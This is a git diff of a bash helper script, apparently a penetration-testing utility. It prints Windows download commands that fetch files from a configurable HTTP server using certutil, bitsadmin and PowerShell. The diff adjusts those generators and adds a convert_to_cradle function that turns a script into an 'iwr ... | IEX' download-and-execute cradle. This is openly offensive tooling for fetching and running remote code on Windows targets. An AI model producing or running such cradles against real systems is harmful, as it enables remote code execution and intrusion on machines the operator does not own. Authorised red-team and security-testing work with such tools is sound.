@@ -59,7 +59,7 @@ generate_windows_download() {
     if [[ ! -z "$windows_download_type" ]]; then
         if [[ "$windows_download_type" == "powershell" ]]; then
             generate_iwr "$1" "$2"
-        elif [[ "$windows_download_type" == "cmd" ]]; then
+        elif [[ "$windows_download_type" == "certutil" ]]; then
             generate_certutil "$1" "$2"
         elif [[ "$windows_download_type" == "bitsadmin" ]]; then
             generate_bitsadmin "$1" "$2"
@@ -83,24 +83,20 @@ generate_certutil() {
         echo "HTTP IP address and port must be set before running certutil."
         return 1
     fi
-    echo "(certutil -urlcache -f http://$http_ip:$http_port/$file $outfile);"
+    echo "certutil -urlcache -f http://$http_ip:$http_port/$file $outfile;"
 }
 
 generate_bitsadmin() {
     local file=$1
     local outfile=$2
     if [[ -z $outfile ]]; then
-        outfile=$file
+        outfile="$file"
     fi
-    if [[ -z $temp_dir ]]; then
-        temp_dir="C:\\Windows\\Temp"
-    fi
-    outfile="$temp_dir\\$outfile"
     if [ -z "$http_ip" ] || [ -z "$http_port" ]; then
         echo "HTTP IP address and port must be set before running bitsadmin."
         return 1
     fi    
-    echo "(bitsadmin /Transfer myJob http://$http_ip:$http_port/$file $outfile);"
+    echo "bitsadmin /Transfer myJob http://$http_ip:$http_port/$file $outfile;"
 }
 
 generate_iwr() { 
@@ -126,7 +122,7 @@ generate_iwr_cradle() {
         echo "HTTP IP address and port must be set before running iwr."
         return 1
     fi
-    echo "iwr -Uri http://$http_ip:$http_port/$file  -UseBasicParsing | IEX"    
+    echo "iwr -Uri http://$http_ip:$http_port/$file  -UseBasicParsing | IEX;"
 }
 
 upload_file() {
@@ -319,4 +315,32 @@ download_git_genericzip() {
         mv "$dir_name-$(basename "$zip_name" .zip)" "$dir_name"
         rm "$zip_name"
     fi    
+}
+
+is_base64_string() {
+    local string=$1
+    if [[ -z $string ]]; then
+        echo "Usage: is_base64_string <string>"
+        return 1
+    fi
+    if [[ $string =~ ^([A-Za-z0-9+/]{4})*([A-Za-z0-9+/]{2}==|[A-Za-z0-9+/]{3}=)?$ ]]; then
+        return 0
+    else
+        return 1
+    fi
+}
+
+convert_to_cradle() {
+    local script=$1
+    if [[ -z $script ]]; then
+        echo "Usage: convert_to_cradle <script>"
+        return 1
+    fi
+    local output_file="cradle_$RANDOM_cradle.txt"
+    if [[ ! -z $target_cradle_file ]]; then
+        output_file="$target_cradle_file"
+    fi
+    echo -n "$script" > "$output_file"
+    output_cmd=$(generate_iwr_cradle "$output_file")
+    echo "$output_cmd"
 }
